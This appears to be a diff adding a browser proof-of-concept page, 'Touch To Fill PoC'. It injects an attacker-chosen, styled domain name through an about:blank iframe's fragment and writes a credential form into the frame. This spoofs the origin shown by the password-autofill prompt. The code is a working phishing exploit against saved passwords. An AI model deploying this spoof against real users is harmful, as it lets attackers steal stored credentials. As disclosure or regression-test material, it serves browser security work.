@@ -1,0 +1,61 @@
+
+<!DOCTYPE html>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Touch To Fill PoC</title>
+
+<body style="margin:0">
+
+<script>
+const params = new URLSearchParams(location.search);
+const spoof = params.get('as') || 'login.a.test';
+const big = params.has('big');
+
+const markup =
+  '<br><font color="#1a73e8"><big><b>' +
+  spoof +
+  '</b></big></font>';
+
+const form = `
+<body style="margin:0">
+<form action="/echo" method="POST">
+  <input name="u"
+    autocomplete="username"
+    placeholder="user">
+
+  <input name="p"
+    type="password"
+    autocomplete="current-password"
+    placeholder="Tap to sign in"
+    style="height:${big ? '85vh' : '48px'}">
+
+  <input type="submit" value="Sign in">
+</form>
+`;
+
+const frame = document.createElement('iframe');
+frame.src = 'about:blank#' + markup;
+frame.style = `
+  position:absolute;
+  top:0;
+  left:0;
+  width:100%;
+  height:${big ? '100%' : '200px'};
+  border:0;
+`;
+
+document.body.appendChild(frame);
+
+(function inject() {
+  if (!frame.contentWindow.location.hash) {
+    return setTimeout(inject, 0);
+  }
+
+  const doc = frame.contentWindow.document;
+  doc.open();
+  doc.write(form);
+  doc.close();
+
+  window.pocReady = true;
+})();
+</script>
+</body>
